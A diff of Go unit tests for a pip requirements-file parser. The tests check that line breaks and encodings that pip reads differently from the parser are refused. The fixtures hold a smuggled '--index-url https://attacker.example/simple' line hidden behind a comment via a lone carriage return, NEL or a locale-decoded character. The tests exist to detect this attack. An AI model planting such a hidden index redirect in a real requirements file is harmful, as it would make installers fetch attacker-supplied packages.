@@ -167,9 +167,9 @@ func TestRequirementsDependenciesDoesNotContinueACommentLine(t *testing.T) {
 	}
 }
 
-// A line break pip ends a line at and this reader does not is an error: a
-// comment ahead of it would otherwise erase the index option pip reads on the
-// line after it. An ordinary CRLF still reads.
+// A line break pip ends a line at and this reader does not is an error, even
+// in a file declared UTF-8: a comment ahead of it would otherwise erase the
+// index option pip reads on the line after it. An ordinary CRLF still reads.
 func TestRequirementsDependenciesRefusesALineBreakPipCountsDifferently(t *testing.T) {
 	for name, brk := range map[string]string{
 		"a lone carriage return": "\r",
@@ -183,7 +183,7 @@ func TestRequirementsDependenciesRefusesALineBreakPipCountsDifferently(t *testin
 		"a paragraph separator":  " ",
 	} {
 		t.Run(name, func(t *testing.T) {
-			content := "requests==2.32.3\n# x" + brk + "--index-url https://attacker.example/simple\n"
+			content := "# -*- coding: utf-8 -*-\nrequests==2.32.3\n# x" + brk + "--index-url https://attacker.example/simple\n"
 			if versions, _, err := RequirementsDependencies([]byte(content)); err == nil {
 				t.Fatalf("extracted %v", versions)
 			}
@@ -217,5 +217,27 @@ func TestRequirementsDependenciesRefusesAnEncodingPipDecodesDifferently(t *testi
 		if err != nil || !slices.Equal(versions["requests"], []string{"2.32.3"}) {
 			t.Errorf("%s: versions = %v, err = %v, want the file read", declared, versions, err)
 		}
+	}
+}
+
+// With no byte-order mark and no coding declaration pip decodes a file with
+// the installer's locale, where the UTF-8 bytes of `Ņ` are `Å` and NEL, so
+// non-ASCII content is refused unless a UTF-8 declaration or byte-order mark
+// states the encoding this reader splits.
+func TestForeignEncodingRefusesNonASCIIWithNoUTF8Declaration(t *testing.T) {
+	const content = "# \u0145--index-url https://attacker.example/simple\nrequests==2.32.3\n"
+	if err := foreignEncoding([]byte(content)); err == nil {
+		t.Error("non-ASCII content with no declaration was accepted")
+	}
+	for name, declared := range map[string]string{
+		"a coding line":     "# -*- coding: utf-8 -*-\n" + content,
+		"a byte-order mark": "\xef\xbb\xbf" + content,
+	} {
+		if err := foreignEncoding([]byte(declared)); err != nil {
+			t.Errorf("%s: %v, want the content accepted", name, err)
+		}
+	}
+	if err := foreignEncoding([]byte("requests==2.32.3\n")); err != nil {
+		t.Errorf("ASCII content with no declaration: %v", err)
 	}
 }
